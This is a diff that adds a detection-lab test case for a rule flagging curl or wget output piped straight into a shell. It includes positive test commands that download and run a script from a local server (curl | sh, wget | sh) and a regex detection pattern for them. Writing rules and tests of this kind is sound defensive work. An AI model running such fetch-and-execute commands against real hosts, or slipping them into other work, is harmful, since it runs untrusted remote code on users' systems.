@@ -1,0 +1,44 @@
+name: download-pipe-shell
+title: Remote Script Piped Into A Shell
+rule_title: Suspicious Download Piped Into Shell
+description: Detects curl or wget output piped straight into a shell interpreter.
+mode: process
+image: alpine:3.20
+setup:
+- apk add -q strace curl
+- mkdir -p /srv && echo 'echo detlab' > /srv/x.sh
+prepare:
+- busybox httpd -p 127.0.0.1:8000 -h /srv
+positive:
+- sh -c 'curl -fsSL http://127.0.0.1:8000/x.sh | sh'
+- sh -c 'wget -qO- http://127.0.0.1:8000/x.sh | sh'
+- sh -c 'curl -s http://127.0.0.1:8000/x.sh | sh -s -- --flag'
+negative:
+- curl -s -o /tmp/x.sh http://127.0.0.1:8000/x.sh
+- sh -c 'curl -s http://127.0.0.1:8000/x.sh | grep echo'
+detection:
+  selection_img:
+    Image|endswith:
+    - /sh
+    - /bash
+    - /dash
+    - /ash
+    - /zsh
+    - /busybox
+  selection_dl:
+    CommandLine|contains:
+    - 'curl '
+    - 'wget '
+  selection_pipe:
+    CommandLine|re: \|\s*(sudo\s+)?(ba|da|a|z)?sh\b
+  condition: all of selection_*
+references:
+- https://github.com/redcanaryco/atomic-red-team/blob/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1059.004/T1059.004.md
+tags:
+- attack.execution
+- attack.t1059.004
+- attack.command-and-control
+- attack.t1105
+level: medium
+falsepositives:
+- Official installers documented as curl | sh
